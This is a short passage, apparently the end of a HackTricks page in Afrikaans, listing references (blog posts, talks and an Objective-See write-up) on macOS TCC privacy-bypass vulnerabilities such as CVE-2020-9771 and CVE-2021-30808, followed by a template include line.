+- [20] [theevilbit - CVE-2020-9771: omseiling van TCC en voorregverhoging met mount_apfs](https://theevilbit.github.io/posts/cve_2020_9771/)
+- [21] [theevilbit - CVE-2021-30808: omseiling van TCC deur oor die TCC-databasis te monteer](https://theevilbit.github.io/posts/cve-2021-30808/)
+- [22] [Meer as 20 maniere om jou macOS-privaatheidsmeganismes te omseil](https://www.youtube.com/watch?v=W9GxnP8c8FU)
+- [23] [’n Verpletterende oorwinning teen TCC - Meer as 20 NUWE maniere om jou macOS-privaatheidsmeganismes te omseil](https://www.youtube.com/watch?v=a9hsxPdRxsY)
+- [24] [Van Spotlight tot Apple Intelligence — Misbruik van ’n 0-dag om die data te steel wat macOS se KI aandryf](https://objective-see.org/blog/blog_0x81.html)
 {{#include ../../../../../banners/hacktricks-training.md}}
